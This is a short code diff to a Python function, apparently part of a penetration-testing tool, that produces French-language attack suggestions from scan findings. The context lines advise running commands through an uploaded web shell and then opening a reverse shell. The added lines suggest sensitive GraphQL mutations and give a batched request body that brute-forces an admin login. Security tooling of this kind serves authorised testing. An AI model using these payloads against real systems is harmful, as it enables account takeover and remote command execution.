@@ -470,6 +470,19 @@ def _enum_quests(state: State, sig: dict) -> list[dict]:
                              f"{f.detail} Le jeton seul s'affiche ; ajoute ?c=<commande> à l'URL pour en lancer "
                              "une, puis un reverse shell par la même voie.",
                              request={"test": "upload", "method": "GET", "url": f.url, "body": "", "headers": ""}))
+        elif f.source == "graphql" and "Introspection" in f.title:
+            out.append(_enum(f"graphql:{_key(f.url)}", "medium", f.title,
+                             f"Opérations exposées : {f.detail} Essaie une mutation sensible (changePassword, "
+                             "isAdmin, resetPassword…) avec les arguments vus ici, dans le Repeater.",
+                             request={"method": "POST", "url": f.url, "headers": "Content-Type: application/json",
+                                      "body": '{"query": "mutation { }"}'}))
+        elif f.source == "graphql" and f.title == "Batching GraphQL accepté":
+            out.append(_enum(f"graphql-batch:{_key(f.url)}", "low", f.title,
+                             "Empile plusieurs tentatives de connexion dans un seul lot pour contourner une "
+                             "limite de tentatives (brute force sur un mot de passe ou un jeton).",
+                             request={"method": "POST", "url": f.url, "headers": "Content-Type: application/json",
+                                      "body": '[{"query": "mutation { login(user:\\"admin\\", password:\\"a\\") }"}, '
+                                              '{"query": "mutation { login(user:\\"admin\\", password:\\"b\\") }"}]'}))
 
     for f in findings:
         if f.url and _GIT.search(f.url):
